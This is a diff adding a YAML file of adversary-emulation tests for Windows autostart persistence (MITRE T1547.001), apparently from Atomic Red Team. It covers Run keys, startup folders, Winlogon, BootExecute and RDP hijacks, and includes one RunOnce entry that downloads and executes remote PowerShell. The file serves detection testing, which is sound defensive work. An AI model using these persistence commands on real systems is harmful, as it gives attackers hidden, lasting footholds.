@@ -1,0 +1,491 @@
+technique_id: T1547.001
+name: 'Boot or Logon Autostart Execution: Registry Run Keys / Startup Folder'
+platform: windows
+tests:
+- name: Reg Key Run
+  description: 'Run Key Persistence
+
+
+    Upon successful execution, cmd.exe will modify the registry by adding \"native
+    Red Team\" to the Run key. Output will be via stdout.'
+  command: 'REG ADD "HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" /V "Atomic
+    Red Team" /t REG_SZ /F /D "#{command_to_execute}"
+
+    '
+  cleanup: 'REG DELETE "HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" /V "Atomic
+    Red Team" /f >nul 2>&1
+
+    '
+  input_arguments:
+    command_to_execute:
+      description: Thing to Run
+      type: path
+      default: C:\Path\AtomicRedTeam.exe
+- name: Reg Key RunOnce
+  description: 'RunOnce Key Persistence.
+
+
+    Upon successful execution, cmd.exe will modify the registry to load AtomicRedTeam.dll
+    to RunOnceEx. Output will be via stdout.'
+  command: 'REG ADD HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnceEx\0001\Depend
+    /v 1 /d "#{thing_to_execute}"
+
+    '
+  cleanup: 'REG DELETE HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnceEx\0001\Depend
+    /v 1 /f >nul 2>&1
+
+    '
+  input_arguments:
+    thing_to_execute:
+      description: Thing to Run
+      type: path
+      default: C:\Path\AtomicRedTeam.dll
+- name: PowerShell Registry RunOnce
+  description: 'RunOnce Key Persistence via PowerShell
+
+    Upon successful execution, a new entry will be added to the runonce item in the
+    registry.'
+  command: '$RunOnceKey = "#{reg_key_path}"
+
+    set-itemproperty $RunOnceKey "NextRun" ''#{thing_to_execute} "IEX (New-Object
+    Net.WebClient).DownloadString(`"https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1547.001/src/Discovery.bat`")"''
+
+    '
+  cleanup: 'Remove-ItemProperty -Path #{reg_key_path} -Name "NextRun" -Force -ErrorAction
+    Ignore
+
+    '
+  input_arguments:
+    thing_to_execute:
+      description: Thing to Run
+      type: path
+      default: powershell.exe
+    reg_key_path:
+      description: Path to registry key to update
+      type: path
+      default: HKLM:\Software\Microsoft\Windows\CurrentVersion\RunOnce
+- name: Suspicious vbs file run from startup Folder
+  description: "vbs files can be placed in and ran from the startup folder to maintain\
+    \ persistance. Upon execution, \"T1547.001 Hello, World VBS!\" will be displayed\
+    \ twice. \nAdditionally, the new files can be viewed in the \"$env:APPDATA\\Microsoft\\\
+    Windows\\Start Menu\\Programs\\Startup\"\nfolder and will also run when the computer\
+    \ is restarted and the user logs in."
+  command: 'Copy-Item "$PathToAtomicsFolder\T1547.001\src\vbsstartup.vbs" "$env:APPDATA\Microsoft\Windows\Start
+    Menu\Programs\Startup\vbsstartup.vbs"
+
+    Copy-Item "$PathToAtomicsFolder\T1547.001\src\vbsstartup.vbs" "C:\ProgramData\Microsoft\Windows\Start
+    Menu\Programs\StartUp\vbsstartup.vbs"
+
+    cscript.exe "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\vbsstartup.vbs"
+
+    cscript.exe "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\vbsstartup.vbs"
+
+    '
+  cleanup: 'Remove-Item "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\vbsstartup.vbs"
+    -ErrorAction Ignore
+
+    Remove-Item "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\vbsstartup.vbs"
+    -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: Suspicious jse file run from startup Folder
+  description: "jse files can be placed in and ran from the startup folder to maintain\
+    \ persistance.\nUpon execution, \"T1547.001 Hello, World JSE!\" will be displayed\
+    \ twice. \nAdditionally, the new files can be viewed in the \"$env:APPDATA\\Microsoft\\\
+    Windows\\Start Menu\\Programs\\Startup\"\nfolder and will also run when the computer\
+    \ is restarted and the user logs in."
+  command: 'Copy-Item "$PathToAtomicsFolder\T1547.001\src\jsestartup.jse" "$env:APPDATA\Microsoft\Windows\Start
+    Menu\Programs\Startup\jsestartup.jse"
+
+    Copy-Item "$PathToAtomicsFolder\T1547.001\src\jsestartup.jse" "C:\ProgramData\Microsoft\Windows\Start
+    Menu\Programs\StartUp\jsestartup.jse"
+
+    cscript.exe /E:Jscript "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\jsestartup.jse"
+
+    cscript.exe /E:Jscript "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\jsestartup.jse"
+
+    '
+  cleanup: 'Remove-Item "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\jsestartup.jse"
+    -ErrorAction Ignore
+
+    Remove-Item "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\jsestartup.jse"
+    -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: Suspicious bat file run from startup Folder
+  description: 'bat files can be placed in and executed from the startup folder to
+    maintain persistance
+
+
+    Upon execution, cmd will be run and immediately closed. Additionally, the new
+    files can be viewed in the "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup"
+
+    folder and will also run when the computer is restarted and the user logs in.'
+  command: 'Copy-Item "$PathToAtomicsFolder\T1547.001\src\batstartup.bat" "$env:APPDATA\Microsoft\Windows\Start
+    Menu\Programs\Startup\batstartup.bat"
+
+    Copy-Item "$PathToAtomicsFolder\T1547.001\src\batstartup.bat" "C:\ProgramData\Microsoft\Windows\Start
+    Menu\Programs\StartUp\batstartup.bat"
+
+    Start-Process "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\batstartup.bat"
+
+    Start-Process "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\batstartup.bat"
+
+    '
+  cleanup: 'Remove-Item "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\batstartup.bat"
+    -ErrorAction Ignore
+
+    Remove-Item "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\batstartup.bat"
+    -ErrorAction Ignore
+
+    '
+  input_arguments: {}
+- name: Add Executable Shortcut Link to User Startup Folder
+  description: Adds a non-malicious executable shortcut link to the current users
+    startup directory. Test can be verified by going to the users startup directory
+    and checking if the shortcut link exists.
+  command: '$Target = "C:\Windows\System32\calc.exe"
+
+    $ShortcutLocation = "$home\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\calc_exe.lnk"
+
+    $WScriptShell = New-Object -ComObject WScript.Shell
+
+    $Create = $WScriptShell.CreateShortcut($ShortcutLocation)
+
+    $Create.TargetPath = $Target
+
+    $Create.Save()      '
+  cleanup: Remove-Item "$home\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\calc_exe.lnk"
+    -ErrorAction Ignore
+  input_arguments: {}
+- name: Add persistance via Recycle bin
+  description: 'Add a persistance via Recycle bin [vxunderground](https://github.com/vxunderground/VXUG-Papers/blob/main/The%20Persistence%20Series/Persistence%20via%20Recycle%20Bin/Persistence_via_Recycle_Bin.pdf)
+
+    User have to clic on the recycle bin to lauch the payload (here calc)'
+  command: reg ADD "HKCR\CLSID\{645FF040-5081-101B-9F08-00AA002F954E}\shell\open\command"
+    /ve /d "calc.exe" /f
+  cleanup: reg DELETE "HKCR\CLSID\{645FF040-5081-101B-9F08-00AA002F954E}\shell\open"
+    /f
+  input_arguments: {}
+- name: SystemBC Malware-as-a-Service Registry
+  description: 'This native will create a registry key called socks5_powershell for
+    persistance access
+
+    https://medium.com/walmartglobaltech/systembc-powershell-version-68c9aad0f85c'
+  command: '$RunKey = "#{reg_key_path}"
+
+    Set-ItemProperty -Path $RunKey -Name "socks5_powershell" -Value "#{reg_key_value}"
+
+    '
+  cleanup: 'Remove-ItemProperty -Path #{reg_key_path} -Name "socks5_powershell" -Force
+    -ErrorAction Ignore
+
+    '
+  input_arguments:
+    reg_key_value:
+      description: Thing to Run
+      type: path
+      default: powershell.exe -windowstyle hidden -ExecutionPolicy Bypass -File
+    reg_key_path:
+      description: Path to registry key to update
+      type: path
+      default: HKCU:\Software\Microsoft\Windows\CurrentVersion\Run
+- name: Change Startup Folder - HKLM Modify User Shell Folders Common Startup Value
+  description: "This test will modify the HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\\
+    Windows\\CurrentVersion\\Explorer\\User Shell Folders -V \"Common Startup\" \n\
+    value to point to a new startup folder where a payload could be stored to launch\
+    \ at boot.  *successful execution requires system restart"
+  command: 'New-Item -ItemType Directory -path "#{new_startup_folder}"
+
+    Copy-Item -path "#{payload}" -destination "#{new_startup_folder}"
+
+    Set-ItemProperty -Path  "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\User
+    Shell Folders" -Name "Common Startup" -Value "#{new_startup_folder}"
+
+    '
+  cleanup: 'Set-ItemProperty -Path  "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\User
+    Shell Folders" -Name "Common Startup" -Value "%ProgramData%\Microsoft\Windows\Start
+    Menu\Programs\Startup"
+
+    Remove-Item "#{new_startup_folder}" -Recurse -Force
+
+    '
+  input_arguments:
+    new_startup_folder:
+      description: new startup folder to replace standard one
+      type: string
+      default: $env:TMP\atomictest\
+    payload:
+      description: 'executable to be placed in new startup location '
+      type: string
+      default: C:\Windows\System32\calc.exe
+- name: Change Startup Folder - HKCU Modify User Shell Folders Startup Value
+  description: "This test will modify the HKEY_CURRENT_USER\\SOFTWARE\\Microsoft\\\
+    Windows\\CurrentVersion\\Explorer\\User Shell Folders  -V \"Startup\" value \n\
+    to point to a new startup folder where a payload could be stored to launch at\
+    \ boot.  *successful execution requires system restart"
+  command: 'New-Item -ItemType Directory -path "#{new_startup_folder}"
+
+    Copy-Item -path "#{payload}" -destination "#{new_startup_folder}"
+
+    Set-ItemProperty -Path  "HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\User
+    Shell Folders" -Name "Startup" -Value "#{new_startup_folder}"
+
+    '
+  cleanup: 'Set-ItemProperty -Path  "HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\User
+    Shell Folders" -Name "Startup" -Value "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup"
+
+    Remove-Item "#{new_startup_folder}" -Recurse -Force
+
+    '
+  input_arguments:
+    new_startup_folder:
+      description: new startup folder to replace standard one
+      type: string
+      default: $env:TMP\atomictest\
+    payload:
+      description: 'executable to be placed in new startup location '
+      type: string
+      default: C:\Windows\System32\calc.exe
+- name: HKCU - Policy Settings Explorer Run Key
+  description: "This test will create a new value under HKEY_CURRENT_USER\\Software\\\
+    Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\Run to launch calc.exe\
+    \ on boot. \n*Requires reboot"
+  command: "if (!(Test-Path -Path \"HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\\
+    Policies\\Explorer\")){\n  New-Item -ItemType Key -Path  \"HKCU:\\Software\\Microsoft\\\
+    Windows\\CurrentVersion\\Policies\\Explorer\"\n}\nif (!(Test-Path -Path \"HKCU:\\\
+    Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\Run\")){\n \
+    \ New-Item -ItemType Key -Path  \"HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\\
+    Policies\\Explorer\\Run\"\n}\nSet-ItemProperty -Path  \"HKCU:\\Software\\Microsoft\\\
+    Windows\\CurrentVersion\\Policies\\Explorer\\Run\" -Name \"#{target_key_value_name}\"\
+    \ -Value \"#{payload}\"\n"
+  cleanup: Remove-ItemProperty -Path  "HKCU:\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\Run"
+    -Name "#{target_key_value_name}"
+  input_arguments:
+    target_key_value_name:
+      description: registry value to crate on target key
+      type: string
+      default: atomictest
+    payload:
+      description: payload to execute
+      type: string
+      default: C:\Windows\System32\calc.exe
+- name: HKLM - Policy Settings Explorer Run Key
+  description: "This test will create a HKEY_LOCAL_MACHINE\\Software\\Microsoft\\\
+    Windows\\CurrentVersion\\Policies\\Explorer\\Run key value to launch calc.exe\
+    \ on boot. \n*Requires reboot"
+  command: "if (!(Test-Path -Path \"HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\\
+    Policies\\Explorer\\Run\")){\n  New-Item -ItemType Key -Path  \"HKLM:\\Software\\\
+    Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\Run\"\n}\nSet-ItemProperty\
+    \ -Path  \"HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\\
+    Run\" -Name \"#{target_key_value_name}\" -Value \"#{payload}\"\n"
+  cleanup: Remove-ItemProperty -Path  "HKLM:\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\Run"
+    -Name "#{target_key_value_name}"
+  input_arguments:
+    target_key_value_name:
+      description: registry value to crate on target key
+      type: string
+      default: atomictest
+    payload:
+      description: payload to execute
+      type: string
+      default: C:\Windows\System32\calc.exe
+- name: HKLM - Append Command to Winlogon Userinit KEY Value
+  description: 'This test will append a command to the  HKEY_LOCAL_MACHINE\Software\Microsoft\Windows
+    NT\CurrentVersion\Winlogon\Userinit value to launch calc.exe on boot.
+
+    * Requires reboot'
+  command: '$oldvalue = $(Get-ItemPropertyValue -Path  "HKLM:\Software\Microsoft\Windows
+    NT\CurrentVersion\Winlogon" -Name "Userinit");
+
+    Set-ItemProperty -Path "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    -Name "Userinit-backup" -Value "$oldvalue";
+
+    $newvalue = $oldvalue + " #{payload}";
+
+    Set-ItemProperty -Path  "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    -Name "Userinit" -Value "$newvalue"
+
+    '
+  cleanup: '$oldvalue = $(Get-ItemPropertyValue -Path  "HKLM:\Software\Microsoft\Windows
+    NT\CurrentVersion\Winlogon" -Name ''Userinit-backup'');
+
+    Set-ItemProperty -Path "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    -Name "Userinit" -Value "$oldvalue";
+
+    Remove-ItemProperty -Path  "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    -Name ''Userinit-backup'''
+  input_arguments:
+    payload:
+      description: what to run
+      type: string
+      default: C:\Windows\System32\calc.exe
+- name: 'HKLM - Modify default System Shell - Winlogon Shell KEY Value '
+  description: "This test change the default value of HKEY_LOCAL_MACHINE\\Software\\\
+    Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Shell from \"explorer.exe\" to\
+    \ the full path of \"C:\\Windows\\explorer.exe\" \nto log a change to the key's\
+    \ default value without breaking boot sequence. \nAn atacker will alternatively\
+    \ replace this with a custom shell."
+  command: '$oldvalue = $(Get-ItemPropertyValue -Path  "HKLM:\Software\Microsoft\Windows
+    NT\CurrentVersion\Winlogon" -Name "Shell");
+
+    Set-ItemProperty -Path "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    -Name "Shell-backup" -Value "$oldvalue";
+
+    $newvalue = $oldvalue + ", #{payload}";
+
+    Set-ItemProperty -Path  "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    -Name "Shell" -Value "$newvalue"
+
+    '
+  cleanup: '$oldvalue = $(Get-ItemPropertyValue -Path  "HKLM:\Software\Microsoft\Windows
+    NT\CurrentVersion\Winlogon" -Name ''Shell-backup'');
+
+    Set-ItemProperty -Path "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    -Name "Shell" -Value "$oldvalue";
+
+    Remove-ItemProperty -Path  "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon"
+    -Name ''Shell-backup'''
+  input_arguments:
+    payload:
+      description: what to run
+      type: string
+      default: C:\Windows\explorer.exe
+- name: secedit used to create a Run key in the HKLM Hive
+  description: 'secedit allows to manipulate the HKLM hive of the Windows registry.
+    This test creates a Run key with the keyname calc having calc.exe as the value
+    in the HKLM hive.
+
+    [Reference](https://blueteamops.medium.com/secedit-and-i-know-it-595056dee53d)'
+  command: 'secedit /import /db #{secedit_db} /cfg "#{ini_file}"
+
+    secedit /configure /db #{secedit_db}
+
+    '
+  cleanup: REG DELETE "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" /V "calc"
+    /f >nul 2>&1
+  input_arguments:
+    ini_file:
+      description: INI config template
+      type: string
+      default: $PathToAtomicsFolder\T1547.001\src\regtemplate.ini
+    secedit_db:
+      description: Custom secedit db
+      type: string
+      default: mytemplate.db
+- name: Modify BootExecute Value
+  description: "This test modifies the BootExecute registry value to \"autocheck autoche\
+    \ *\", which can be used to simulate an adversary's attempt to tamper with the\
+    \ system's boot process. \nReference - https://www.welivesecurity.com/wp-content/uploads/2018/09/ESET-LoJax.pdf\n\
+    NOTE that by not saving the correct value, you may inhibit your system from booting\
+    \ properly. Only run on a test system. There is a reg export before running the\
+    \ native."
+  command: 'if (!(Test-Path "$PathToAtomicsFolder\T1547.001\src\SessionManagerBackup.reg"))
+    { reg.exe export "HKLM\SYSTEM\CurrentControlSet\Control\Session Manager" "$PathToAtomicsFolder\T1547.001\src\SessionManagerBackup.reg"
+    /y }
+
+    Set-ItemProperty -Path "HKLM:\SYSTEM\CurrentControlSet\Control\Session Manager"
+    -Name "BootExecute" -Value "#{registry_value}" -Type MultiString
+
+    '
+  cleanup: 'reg.exe import "$PathToAtomicsFolder\T1547.001\src\SessionManagerBackup.reg"
+
+    Remove-Item -Path "$PathToAtomicsFolder\T1547.001\src\SessionManagerBackup.reg"
+    -Force
+
+    '
+  input_arguments:
+    registry_value:
+      description: Registry value to set
+      type: string
+      default: autocheck autoche *
+- name: Allowing custom application to execute during new RDP logon session
+  description: 'When a users logs in to a computer via RDP,Windows will search for
+    the key in HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server\Wds\rdpwd registry
+
+    By default, rdpclip is the value stored. An attacker with administrator privileges
+    can alter the value stored to allow for the custom application to execute during
+    RDP login session.The test will allow running cal rather rdpclip when a user logs
+    in via RDP'
+  command: 'reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server\Wds\rdpwd"
+    /f /v StartupPrograms /t REG_SZ /d "#{malicious_app}"
+
+    '
+  cleanup: reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server\Wds\rdpwd"
+    /f /v StartupPrograms /t REG_SZ /d "rdpclip"
+  input_arguments:
+    malicious_app:
+      description: Application to be executed during successful RDP session
+      type: string
+      default: calc
+- name: Creating Boot Verification Program Key for application execution during successful
+    boot
+  description: 'Microsoft allows users to define a custom boot verification program
+    for those situations by creating the registry key “HKLM\System\CurrentControlSet\Control\BootVerificationProgram”
+    and setting the value of ImagePath to the path of boot verification program.Threat
+    Actor
+
+    can abuse by creating this registry key and providing a malicious application
+    to be executed during successful boot'
+  command: 'reg add HKLM\System\CurrentControlSet\Control\BootVerificationProgram
+    /v ImagePath /t REG_SZ /d "#{malicious_file}"
+
+    '
+  cleanup: reg delete HKLM\System\CurrentControlSet\Control\BootVerificationProgram
+    /f
+  input_arguments:
+    malicious_file:
+      description: Application to be executed during successful boot
+      type: string
+      default: C:\Program Files\Internet Explorer\iexplore.exe
+- name: Add persistence via Windows Context Menu
+  description: 'This native test add persistence taking advantage of the  Windows
+    Context Menu [Hexacorn](https://www.hexacorn.com/blog/2018/07/29/beyond-good-ol-run-key-part-82/)
+
+    User have to right click on the main screen or in the white space of the opened
+    folder (e.g. Size Modify).'
+  command: reg add "HKEY_CLASSES_ROOT\Directory\Background\shell\Size Modify\command"
+    /ve /t REG_SZ /d "C:\Windows\System32\calc.exe" /f
+  cleanup: reg delete "HKEY_CLASSES_ROOT\Directory\Background\shell\Size Modify" /f
+  input_arguments: {}
+- name: Turla Mosquito Run Key Persistence via rundll32 DLL Export
+  description: 'Imitates the Registry Run key persistence used by Turla''s Mosquito
+    backdoor.
+
+
+    Upon successful execution, an `auto_update` value is written to the current user''s
+    Run key pointing to a
+
+    rundll32 invocation of the (benign, by default) DLL.
+
+
+    Reference: https://www.welivesecurity.com/wp-content/uploads/2018/01/ESET_Turla_Mosquito.pdf'
+  command: 'reg export "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" "$env:TEMP\auto_update_runkey_backup.reg"
+    /y
+
+    $runValue = "rundll32.exe `"#{backdoor_dll}`", StartRoutine"
+
+    New-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name
+    "auto_update" -Value $runValue -PropertyType String -Force | Out-Null
+
+    '
+  cleanup: "Remove-ItemProperty -Path \"HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\\
+    Run\" -Name \"auto_update\" -Force -ErrorAction SilentlyContinue\nif (Test-Path\
+    \ \"$env:TEMP\\auto_update_runkey_backup.reg\") {\n  reg import \"$env:TEMP\\\
+    auto_update_runkey_backup.reg\"\n  Remove-Item -Path \"$env:TEMP\\auto_update_runkey_backup.reg\"\
+    \ -Force\n}\nif (Test-Path \"$env:TEMP\\backdoor_dll_installed_by_atomic\") {\n\
+    \  Remove-Item -Path \"#{backdoor_dll}\" -Force -ErrorAction SilentlyContinue\n\
+    \  Remove-Item -Path \"$env:TEMP\\backdoor_dll_installed_by_atomic\" -Force\n\
+    }\n"
+  input_arguments:
+    backdoor_dll:
+      description: Path to the DLL the Run key will invoke via rundll32 (stands in
+        for the Mosquito backdoor).
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\calc.dll
+    backdoor_dll_url:
+      description: URL to download the stand-in DLL from if it is not present on disk
+      type: url
+      default: https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1047/bin/calc.dll
